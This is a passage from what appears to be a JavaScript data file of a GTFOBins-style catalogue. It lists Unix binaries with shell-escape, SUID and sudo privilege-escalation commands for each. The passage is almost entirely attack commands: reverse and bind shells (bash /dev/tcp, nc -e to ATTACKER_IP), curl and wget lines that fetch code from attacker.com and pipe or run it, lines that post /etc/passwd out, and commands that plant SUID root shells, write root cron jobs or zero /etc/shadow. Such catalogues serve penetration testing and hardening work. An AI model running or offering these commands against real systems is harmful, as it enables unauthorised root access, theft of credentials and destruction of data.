+  1441→        code: "vim /etc/passwd\n:r /etc/passwd"
+  1442→      },
+  1443→      {
+  1444→        function: "Write File",
+  1445→        description: "Write to restricted location",
+  1446→        code: "vim -c ':w !sudo tee %' /etc/file"
+  1447→      },
+  1448→      {
+  1449→        function: "SUID Shell",
+  1450→        description: "If vim has SUID",
+  1451→        code: "./vim -c ':! /bin/sh -p'\nor\n./vim -e -c ':!chmod u+s /bin/bash'"
+  1452→      },
+  1453→      {
+  1454→        function: "Reverse Shell",
+  1455→        description: "Reverse shell from vim",
+  1456→        code: "vim -c ':! bash -i >& /dev/tcp/IP/PORT 0>&1'"
+  1457→      }
+  1458→    ],
+  1459→    suidExamples: [
+  1460→      "./vim -c ':! /bin/sh -p'",
+  1461→      "./vim -e -c ':set shell=/bin/sh|shell'"
+  1462→    ],
+  1463→    sudoExamples: [
+  1464→      "sudo vim -c ':! /bin/bash'"
+  1465→    ]
+  1466→  },
+  1467→  {
+  1468→    binary: "find",
+  1469→    description: "GNU Find - search for files in directory hierarchy",
+  1470→    functions: [
+  1471→      {
+  1472→        function: "Shell",
+  1473→        description: "Execute command on found files",
+  1474→        code: "find . -exec /bin/sh \\; -quit"
+  1475→      },
+  1476→      {
+  1477→        function: "Command Execution",
+  1478→        description: "Execute arbitrary command",
+  1479→        code: "find / -name anything -exec whoami \\;"
+  1480→      },
+  1481→      {
+  1482→        function: "SUID Shell",
+  1483→        description: "SUID find to root shell",
+  1484→        code: "./find . -exec /bin/sh -p \\; -quit"
+  1485→      },
+  1486→      {
+  1487→        function: "File Write",
+  1488→        description: "Write to file",
+  1489→        code: "find / -name x -exec echo data \\> /tmp/out \\;"
+  1490→      },
+  1491→      {
+  1492→        function: "Sudo Command",
+  1493→        description: "Via sudo with exec",
+  1494→        code: "sudo find / -exec /bin/bash \\;"
+  1495→      }
+  1496→    ],
+  1497→    suidExamples: [
+  1498→      "./find . -exec /bin/sh -p \\; -quit",
+  1499→      "find / -exec /bin/sh -p \\;"
+  1500→    ],
+  1501→    sudoExamples: [
+  1502→      "sudo find / -exec /bin/bash \\;",
+  1503→      "sudo find . -exec bash \\;"
+  1504→    ]
+  1505→  },
+  1506→  {
+  1507→    binary: "nano",
+  1508→    description: "Nano's ANOther text editor",
+  1509→    functions: [
+  1510→      {
+  1511→        function: "Shell",
+  1512→        description: "Spawn shell from nano",
+  1513→        code: "nano -c '/bin/sh' # Then Ctrl+R, Ctrl+X, reset; sh 2>/dev/null"
+  1514→      },
+  1515→      {
+  1516→        function: "Shell (extended)",
+  1517→        description: "Using extended commands",
+  1518→        code: "nano\nctrl+r\nctrl+x\nreset; sh 2>/dev/null"
+  1519→      },
+  1520→      {
+  1521→        function: "File Read",
+  1522→        description: "Read file",
+  1523→        code: "nano /etc/passwd"
+  1524→      },
+  1525→      {
+  1526→        function: "SUID Shell",
+  1527→        description: "SUID nano",
+  1528→        code: "./nano\n# ctrl+r, ctrl+x\nreset; sh -p"
+  1529→      }
+  1530→    ],
+  1531→    suidExamples: [
+  1532→      "./nano\n# Press Ctrl+R, Ctrl+X\nreset; sh -p"
+  1533→    ],
+  1534→    sudoExamples: [
+  1535→      "sudo nano\n# Press Ctrl+R, Ctrl+X\nreset; sh"
+  1536→    ]
+  1537→  },
+  1538→  {
+  1539→    binary: "less",
+  1540→    description: "File pager program",
+  1541→    functions: [
+  1542→      {
+  1543→        function: "Shell",
+  1544→        description: "Spawn shell from less",
+  1545→        code: "less /etc/passwd\n! /bin/sh"
+  1546→      },
+  1547→      {
+  1548→        function: "Shell (direct)",
+  1549→        description: "Direct invocation",
+  1550→        code: "less '! /bin/sh'"
+  1551→      },
+  1552→      {
+  1553→        function: "File Read",
+  1554→        description: "View file",
+  1555→        code: "less /etc/shadow"
+  1556→      },
+  1557→      {
+  1558→        function: "SUID Shell",
+  1559→        description: "SUID less",
+  1560→        code: "./less /etc/passwd\n! /bin/sh -p"
+  1561→      },
+  1562→      {
+  1563→        function: "Command Execution",
+  1564→        description: "Run command",
+  1565→        code: "less somefile\n! whoami"
+  1566→      }
+  1567→    ],
+  1568→    suidExamples: [
+  1569→      "./less /etc/passwd\n! /bin/sh -p"
+  1570→    ],
+  1571→    sudoExamples: [
+  1572→      "sudo less /etc/passwd\n! /bin/bash"
+  1573→    ]
+  1574→  },
+  1575→  {
+  1576→    binary: "more",
+  1577→    description: "File pager (original)",
+  1578→    functions: [
+  1579→      {
+  1580→        function: "Shell",
+  1581→        description: "Spawn shell from more",
+  1582→        code: "more /etc/passwd\n! /bin/sh"
+  1583→      },
+  1584→      {
+  1585→        function: "SUID Shell",
+  1586→        description: "SUID more",
+  1587→        code: "./more /etc/passwd\n! /bin/sh -p"
+  1588→      }
+  1589→    ],
+  1590→    suidExamples: [
+  1591→      "./more /etc/passwd\n! /bin/sh -p"
+  1592→    ],
+  1593→    sudoExamples: [
+  1594→      "sudo more /etc/passwd\n! /bin/bash"
+  1595→    ]
+  1596→  },
+  1597→  {
+  1598→    binary: "awk",
+  1599→    description: "Pattern scanning and processing language",
+  1600→    functions: [
+  1601→      {
+  1602→        function: "Shell",
+  1603→        description: "Execute shell via awk",
+  1604→        code: "awk 'BEGIN {system(\"/bin/sh\")}'"
+  1605→      },
+  1606→      {
+  1607→        function: "Command Execution",
+  1608→        description: "Run command",
+  1609→        code: "awk '{system(\"whoami\")}' /etc/passwd"
+  1610→      },
+  1611→      {
+  1612→        function: "File Read",
+  1613→        description: "Read file line by line",
+  1614→        code: "awk '{print}' /etc/passwd"
+  1615→      },
+  1616→      {
+  1617→        function: "SUID Shell",
+  1618→        description: "SUID awk",
+  1619→        code: "./awk 'BEGIN {system(\"/bin/sh -p\")}'"
+  1620→      },
+  1621→      {
+  1622→        function: "Sudo Command",
+  1623→        description: "Via sudo",
+  1624→        code: "sudo awk 'BEGIN {system(\"/bin/bash\")}'"
+  1625→      }
+  1626→    ],
+  1627→    suidExamples: [
+  1628→      "./awk 'BEGIN {system(\"/bin/sh -p\")}'"
+  1629→    ],
+  1630→    sudoExamples: [
+  1631→      "sudo awk 'BEGIN {system(\"/bin/bash\")}'"
+  1632→    ]
+  1633→  },
+  1634→  {
+  1635→    binary: "man",
+  1636→    description: "Manual page viewer",
+  1637→    functions: [
+  1638→      {
+  1639→        function: "Shell",
+  1640→        description: "Spawn shell from man",
+  1641→        code: "man man\n! /bin/sh"
+  1642→      },
+  1643→      {
+  1644→        function: "SUID Shell",
+  1645→        description: "SUID man",
+  1646→        code: "./man man\n! /bin/sh -p"
+  1647→      }
+  1648→    ],
+  1649→    suidExamples: [
+  1650→      "./man man\n! /bin/sh -p"
+  1651→    ],
+  1652→    sudoExamples: [
+  1653→      "sudo man man\n! /bin/bash"
+  1654→    ]
+  1655→  },
+  1656→  {
+  1657→    binary: "cp",
+  1658→    description: "Copy files and directories",
+  1659→    functions: [
+  1660→      {
+  1661→        function: "File Copy",
+  1662→        description: "Copy files",
+  1663→        code: "cp /source/file /destination/"
+  1664→      },
+  1665→      {
+  1666→        function: "Overwrite",
+  1667→        description: "Overwrite files (useful with SUID)",
+  1668→        code: "cp /bin/bash /tmp/bash && chmod +xs /tmp/bash"
+  1669→      },
+  1670→      {
+  1671→        function: "SUID Abuse",
+  1672→        description: "Copy SUID binary",
+  1673→        code: "./cp /bin/bash /tmp/rootbash && ./cp /bin/sh /tmp/rootsh"
+  1674→      }
+  1675→    ],
+  1676→    suidExamples: [
+  1677→      "./cp /bin/bash /tmp/bash && /tmp/bash -p"
+  1678→    ],
+  1679→    sudoExamples: [
+  1680→      "sudo cp /bin/bash /tmp/rootbash && sudo chmod +xs /tmp/rootbash"
+  1681→    ]
+  1682→  },
+  1683→  {
+  1684→    binary: "tar",
+  1685→    description: "Tape ARchiver",
+  1686→    functions: [
+  1687→      {
+  1688→        function: "File Extraction",
+  1689→        description: "Extract archive",
+  1690→        code: "tar xf archive.tar"
+  1691→      },
+  1692→      {
+  1693→        function: "Path Write",
+  1694→        description: "Write to arbitrary path",
+  1695→        code: "tar cf /etc/shadow --checkpoint=1 --checkpoint-action=exec=sh"
+  1696→      },
+  1697→      {
+  1698→        function: "SUID Abuse",
+  1699→        description: "SUID tar for file overwrite",
+  1700→        code: "./tar cf /path/to/target --checkpoint-action=exec='chmod u+s /bin/bash'"
+  1701→      }
+  1702→    ],
+  1703→    suidExamples: [
+  1704→      "./tar cf /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh -p"
+  1705→    ],
+  1706→    sudoExamples: [
+  1707→      "sudo tar cf /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash"
+  1708→    ]
+  1709→  },
+  1710→  {
+  1711→    binary: "zip",
+  1712→    description: "Package and compress files",
+  1713→    functions: [
+  1714→      {
+  1715→        function: "Command Execution",
+  1716→        description: "Execute during compression",
+  1717→        code: "zip output.zip input_file -T -TT 'sh #'"
+  1718→      },
+  1719→      {
+  1720→        function: "SUID Shell",
+  1721→        description: "SUID zip",
+  1722→        code: "./zip output.zip input_file -T -TT 'sh -p #'"
+  1723→      }
+  1724→    ],
+  1725→    suidExamples: [
+  1726→      "./zip out.zip /etc/passwd -T -TT '#!sh\n-sh -p'"
+  1727→    ],
+  1728→    sudoExamples: [
+  1729→      "sudo zip out.zip /etc/passwd -T -TT '#!sh\nsh'"
+  1730→    ]
+  1731→  },
+  1732→  {
+  1733→    binary: "wget",
+  1734→    description: "Network downloader",
+  1735→    functions: [
+  1736→      {
+  1737→        function: "File Download",
+  1738→        description: "Download file",
+  1739→        code: "wget http://attacker.com/file -O /local/path"
+  1740→      },
+  1741→      {
+  1742→        function: "Script Download Execute",
+  1743→        description: "Download and execute",
+  1744→        code: "wget http://attacker.com/shell.sh -O /tmp/s && chmod +x /tmp/s && /tmp/s"
+  1745→      },
+  1746→      {
+  1747→        function: "Post Data",
+  1748→        description: "Exfiltrate data",
+  1749→        code: "wget --post-data=@/etc/passwd http://attacker.com/collect"
+  1750→      },
+  1751→      {
+  1752→        function: "SUID Abuse",
+  1753→        description: "SUID wget for overwrite",
+  1754→        code: "./wget http://attacker.com/backdoor -O /usr/bin/backdoor"
+  1755→      }
+  1756→    ],
+  1757→    suidExamples: [
+  1758→      "./wget http://attacker.com/shell -O /tmp/sh && chmod +x /tmp/sh && /tmp/sh"
+  1759→    ],
+  1760→    sudoExamples: [
+  1761→      "sudo wget http://attacker.com/shell -O /usr/local/bin/shell"
+  1762→    ]
+  1763→  },
+  1764→  {
+  1765→    binary: "curl",
+  1766→    description: "Transfer data from or to server",
+  1767→    functions: [
+  1768→      {
+  1769→        function: "File Download",
+  1770→        description: "Download file",
+  1771→        code: "curl http://attacker.com/file -o /local/path"
+  1772→      },
+  1773→      {
+  1774→        function: "Script Download Execute",
+  1775→        description: "Download and pipe to shell",
+  1776→        code: "curl http://attacker.com/shell.sh | bash"
+  1777→      },
+  1778→      {
+  1779→        function: "Exfiltrate",
+  1780→        description: "Send data out",
+  1781→        code: "curl --data @/etc/passwd http://attacker.com/collect"
+  1782→      },
+  1783→      {
+  1784→        function: "SUID Abuse",
+  1785→        description: "SUID curl",
+  1786→        code: "./curl http://attacker.com/backdoor -o /tmp/bd && /tmp/bd"
+  1787→      }
+  1788→    ],
+  1789→    suidExamples: [
+  1790→      "./curl http://attacker.com/shell.sh | sh"
+  1791→    ],
+  1792→    sudoExamples: [
+  1793→      "sudo curl http://attacker.com/shell.sh | bash"
+  1794→    ]
+  1795→  },
+  1796→  {
+  1797→    binary: "nc",
+  1798→    description: "NetCat - networking utility",
+  1799→    functions: [
+  1800→      {
+  1801→        function: "Reverse Shell",
+  1802→        description: "Connect back to attacker",
+  1803→        code: "nc -e /bin/sh ATTACKER_IP PORT"
+  1804→      },
+  1805→      {
+  1806→        function: "Bind Shell",
+  1807→        description: "Listen for connection",
+  1808→        code: "nc -lvnp PORT -e /bin/sh"
+  1809→      },
+  1810→      {
+  1811→        function: "Port Scan",
+  1812→        description: "Scan ports",
+  1813→        code: "nc -zv TARGET START_PORT-END_PORT"
+  1814→      },
+  1815→      {
+  1816→        function: "File Transfer",
+  1817→        description: "Transfer files",
+  1818→        code: "nc -lvnp PORT < file_to_send"
+  1819→      },
+  1820→      {
+  1821→        function: "SUID Shell",
+  1822→        description: "SUID nc",
+  1823→        code: "./nc -e /bin/sh -lp PORT"
+  1824→      }
+  1825→    ],
+  1826→    suidExamples: [
+  1827→      "./nc -e /bin/sh -lp 4444",
+  1828→      "./nc ATTACKER_IP 4444 -e /bin/sh -p"
+  1829→    ],
+  1830→    sudoExamples: [
+  1831→      "sudo nc -e /bin/bash -lp 4444"
+  1832→    ]
+  1833→  },
+  1834→  {
+  1835→    binary: "nmap",
+  1836→    description: "Network exploration tool",
+  1837→    functions: [
+  1838→      {
+  1839→        function: "Shell (interactive mode)",
+  1840→        description: "Enter nmap interactive shell",
+  1841→        code: "nmap\n!sh"
+  1842→      },
+  1843→      {
+  1844→        function: "Shell (script)",
+  1845→        description: "Using NSE scripts",
+  1846→        code: "nmap --script=shell 127.0.0.1"
+  1847→      },
+  1848→      {
+  1849→        function: "Command Execution",
+  1850→        description: "Execute via NSE",
+  1851→        code: "echo \"os.execute('/bin/sh')\" > shell.nse && nmap --script=shell.nse"
+  1852→      },
+  1853→      {
+  1854→        function: "SUID Shell",
+  1855→        description: "Older nmap versions",
+  1856→        code: "./nmap\n! /bin/sh -p"
+  1857→      }
+  1858→    ],
+  1859→    suidExamples: [
+  1860→      "./nmap\n:interactive\n! /bin/sh -p"
+  1861→    ],
+  1862→    sudoExamples: [
+  1863→      "sudo nmap\n:interactive\n! /bin/bash"
+  1864→    ]
+  1865→  },
+  1866→  {
+  1867→    binary: "git",
+  1868→    description: "Distributed version control system",
+  1869→    functions: [
+  1870→      {
+  1871→        function: "Shell",
+  1872→        description: "Git shell escape",
+  1873→        code: "git help config\n!/bin/sh"
+  1874→      },
+  1875→      {
+  1876→        function: "Command Execution",
+  1877→        description: "Via git hooks",
+  1878→        code: "GIT_EDITOR='/bin/sh' git commit"
+  1879→      },
+  1880→      {
+  1881→        function: "SUID Shell",
+  1882→        description: "SUID git",
+  1883→        code: "./git -p help config\n!/bin/sh"
+  1884→      }
+  1885→    ],
+  1886→    suidExamples: [
+  1887→      "./git -p help config\n!/bin/sh -p"
+  1888→    ],
+  1889→    sudoExamples: [
+  1890→      "sudo git help config\n!/bin/bash"
+  1891→    ]
+  1892→  },
+  1893→  {
+  1894→    binary: "ftp",
+  1895→    description: "File Transfer Protocol client",
+  1896→    functions: [
+  1897→      {
+  1898→        function: "Shell",
+  1899→        description: "FTP shell escape",
+  1900→        code: "ftp\n! /bin/sh"
+  1901→      },
+  1902→      {
+  1903→        function: "SUID Shell",
+  1904→        description: "SUID ftp",
+  1905→        code: "./ftp\n! /bin/sh -p"
+  1906→      }
+  1907→    ],
+  1908→    suidExamples: [
+  1909→      "./ftp\n! /bin/sh -p"
+  1910→    ],
+  1911→    sudoExamples: [
+  1912→      "sudo ftp\n! /bin/bash"
+  1913→    ]
+  1914→  },
+  1915→  {
+  1916→    binary: "tcpdump",
+  1917→    description: "Network packet dump tool",
+  1918→    functions: [
+  1919→      {
+  1920→        function: "Command Execution",
+  1921→        description: "Execute via postrotate command",
+  1922→        code: "tcpdump -ln -i eth0 -w /dev/null -W 1 -G 1 -z /bin/sh -z ./"
+  1923→      },
+  1924→      {
+  1925→        function: "SUID Shell",
+  1926→        description: "SUID tcpdump",
+  1927→        code: "./tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z ./runme -z ./"
+  1928→      }
+  1929→    ],
+  1930→    suidExamples: [
+  1931→      "./tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /bin/sh -z ./"
+  1932→    ],
+  1933→    sudoExamples: [
+  1934→      "sudo tcpdump -ln -i eth0 -w /dev/null -W 1 -G 1 -z /bin/bash -z ./"
+  1935→    ]
+  1936→  },
+  1937→  {
+  1938→    binary: "chmod",
+  1939→    description: "Change file modes",
+  1940→    functions: [
+  1941→      {
+  1942→        function: "Set SUID",
+  1943→        description: "Set SUID bit on binary",
+  1944→        code: "./chmod u+s /bin/bash"
+  1945→      },
+  1946→      {
+  1947→        function: "Permission Change",
+  1948→        description: "Modify permissions",
+  1949→        code: "./chmod 777 /etc/shadow"
+  1950→      }
+  1951→    ],
+  1952→    suidExamples: [
+  1953→      "./chmod u+s /bin/bash && /bin/bash -p"
+  1954→    ],
+  1955→    sudoExamples: [
+  1956→      "sudo chmod u+s /bin/bash"
+  1957→    ]
+  1958→  },
+  1959→  {
+  1960→    binary: "chown",
+  1961→    description: "Change file owner",
+  1962→    functions: [
+  1963→      {
+  1964→        function: "Ownership Change",
+  1965→        description: "Change file owner to root",
+  1966→        code: "./chown root:root /backdoor && chmod u+s /backdoor"
+  1967→      }
+  1968→    ],
+  1969→    suidExamples: [
+  1970→      "./chown root:root /tmp/shell && ./chmod u+s /tmp/shell"
+  1971→    ],
+  1972→    sudoExamples: [
+  1973→      "sudo chown root:root /tmp/shell && sudo chmod u+s /tmp/shell"
+  1974→    ]
+  1975→  },
+  1976→  {
+  1977→    binary: "dd",
+  1978→    description: "Convert and copy a file",
+  1979→    functions: [
+  1980→      {
+  1981→        function: "Disk/Image Operations",
+  1982→        description: "Disk operations",
+  1983→        code: "dd if=/dev/sda of=disk.img bs=1M"
+  1984→      },
+  1985→      {
+  1986→        function: "File Write",
+  1987→        description: "Write to file",
+  1988→        code: "dd of=/etc/crontab <<< '* * * * * root /bin/bash'"
+  1989→      }
+  1990→    ],
+  1991→    suidExamples: [
+  1992→      "./dd if=/dev/zero of=/etc/crontab bs=1 count=1 conv=notrunc"
+  1993→    ],
+  1994→    sudoExamples: [
+  1995→      "sudo dd if=/dev/zero of=/etc/shadow bs=1 count=1"
+  1996→    ]
+  1997→  },
+  1998→  {
+  1999→    binary: "base64",
+  2000→    description: "Base64 encode/decode",
+
+[showing lines 1-2000 of 3164; use offset=2001 with limit to continue reading]
